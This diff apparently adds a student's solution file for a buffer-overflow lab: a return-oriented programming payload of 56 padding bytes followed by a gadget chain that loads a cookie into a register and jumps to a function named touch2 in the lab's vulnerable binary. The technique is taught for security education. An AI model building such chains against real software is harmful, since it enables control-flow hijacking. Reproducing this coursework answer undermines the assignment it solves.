@@ -1,0 +1,19 @@
+/* Phase 4: ROP attack to call touch2 with cookie */
+/* Cookie: 0x11560ebd */
+/* Gadgets:
+   popq %rax @ 0x555555555df1
+   movq %rax, %rdi @ 0x555555555ddb
+   touch2 @ 0x555555555c64
+*/
+
+00 00 00 00 00 00 00 00   /* padding bytes 1-8 */
+00 00 00 00 00 00 00 00   /* padding bytes 9-16 */
+00 00 00 00 00 00 00 00   /* padding bytes 17-24 */
+00 00 00 00 00 00 00 00   /* padding bytes 25-32 */
+00 00 00 00 00 00 00 00   /* padding bytes 33-40 */
+00 00 00 00 00 00 00 00   /* padding bytes 41-48 */
+00 00 00 00 00 00 00 00   /* padding bytes 49-56 */
+f1 5d 55 55 55 55 00 00   /* gadget 1: popq %rax */
+bd 0e 56 11 00 00 00 00   /* cookie value */
+db 5d 55 55 55 55 00 00   /* gadget 2: movq %rax, %rdi */
+64 5c 55 55 55 55 00 00   /* touch2 */
